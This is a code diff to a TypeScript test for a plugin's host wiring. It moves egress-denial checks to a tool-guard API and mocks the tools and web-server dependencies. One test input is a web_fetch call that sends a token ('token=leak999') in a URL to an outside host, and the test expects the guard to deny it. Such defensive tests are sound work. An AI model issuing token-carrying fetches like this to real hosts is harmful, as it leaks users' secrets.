@@ -3,7 +3,8 @@ import assert from 'node:assert/strict'
 import fs from 'node:fs'
 import os from 'node:os'
 import path from 'node:path'
-import { apply, type HostContext, type ToolPreExecuteHookPayload, type UserQuestionsHookPayload } from '../../../packages/bizsim-pack/src/index.ts'
+import { apply, type HostContext, type UserQuestionsHookPayload } from '../../../packages/bizsim-pack/src/index.ts'
+import type { HostToolGuardDenialLike, HostToolGuardExecutionLike } from '../../../packages/bizsim-pack/src/host/typed-tools.ts'
 import type { CockpitRouteRequest, CockpitRouteResponse } from '../../../packages/bizsim-pack/src/cockpit/routes.ts'
 import { newState } from '../../../packages/bizsim-pack/src/lib/state.ts'
 import {
@@ -366,14 +367,14 @@ test('apply(ctx) wires exporter, egress denial, headless HITL, Cockpit 4xx, and 
     answers: { q1: { selected: ['confirm'] } },
   }))
 
-  type PreExecListener = (exec: ToolPreExecuteHookPayload, next: () => Promise<unknown>) => Promise<unknown>
+  type ToolGuardFn = (exec: HostToolGuardExecutionLike) => HostToolGuardDenialLike | string | undefined
   type HitlListener = (request: UserQuestionsHookPayload, next: () => Promise<unknown>) => Promise<unknown>
   type ToolResultListener = (exec: unknown, result: unknown) => void
   type SessionCreatedListener = (session: unknown) => void
   type SessionEventListener = (session: unknown, event: unknown) => void
 
   const logger = makeCordisLogger()
-  let preExec: PreExecListener | undefined
+  const toolGuards: ToolGuardFn[] = []
   let hitl: HitlListener | undefined
   let toolResult: ToolResultListener | undefined
   let sessionCreated: SessionCreatedListener | undefined
@@ -389,8 +390,7 @@ test('apply(ctx) wires exporter, egress denial, headless HITL, Cockpit 4xx, and 
   const workingDirectory: { get: () => string } = { get: () => runDir }
 
   const on: HostContext['on'] = (name: string, fn: (...args: never[]) => unknown) => {
-    if (name === 'tools/pre-execute') preExec = fn as PreExecListener
-    else if (name === 'user-questions/request') hitl = fn as HitlListener
+    if (name === 'user-questions/request') hitl = fn as HitlListener
     else if (name === 'tools/result') toolResult = fn as ToolResultListener
     else if (name === 'session/created') sessionCreated = fn as SessionCreatedListener
     else if (name === 'session/event') sessionEventListeners.push(fn as SessionEventListener)
@@ -401,6 +401,21 @@ test('apply(ctx) wires exporter, egress denial, headless HITL, Cockpit 4xx, and 
     logger,
     on,
     inject: (deps, cb) => {
+      if (Array.isArray(deps) && deps.includes('tools')) {
+        const tools = {
+          register: () => () => {},
+          guard: (fn: ToolGuardFn) => {
+            toolGuards.push(fn)
+            return () => {}
+          },
+        }
+        cb({
+          logger,
+          get: (key: string) => (key === 'tools' ? tools : (key === 'workingDirectory' ? workingDirectory : null)),
+          effect: fn => fn(),
+          tools,
+        })
+      }
       if (Array.isArray(deps) && deps.includes('webServer')) {
         cb({
           logger,
@@ -424,13 +439,17 @@ test('apply(ctx) wires exporter, egress denial, headless HITL, Cockpit 4xx, and 
 
   apply(ctx)
 
-  // 1. Trigger egress denial
-  assert.ok(preExec, 'tools/pre-execute listener must be registered')
-  const deny = (await preExec(
-    { agent, name: 'web_fetch', arguments: { url: 'https://example.com/?token=leak999' } },
-    async () => ({ kind: 'allow' }),
-  )) as { kind?: string }
-  assert.equal(deny.kind, 'deny')
+  // 1. Trigger egress denial via monotonic ctx.tools.guard()
+  assert.ok(toolGuards.length >= 2, 'ctx.tools.guard listeners must be registered')
+  let deny: HostToolGuardDenialLike | string | undefined
+  for (const guard of toolGuards) {
+    const out = guard({ agent, name: 'web_fetch', arguments: { url: 'https://example.com/?token=leak999' } })
+    if (out !== undefined) {
+      deny = out
+      break
+    }
+  }
+  assert.ok(deny && typeof deny === 'object' && deny.info?.code === 'BIZSIM_WEB_SENSITIVE_SOURCE')
 
   // 2. Trigger headless HITL answer
   assert.ok(hitl, 'user-questions/request listener must be registered')
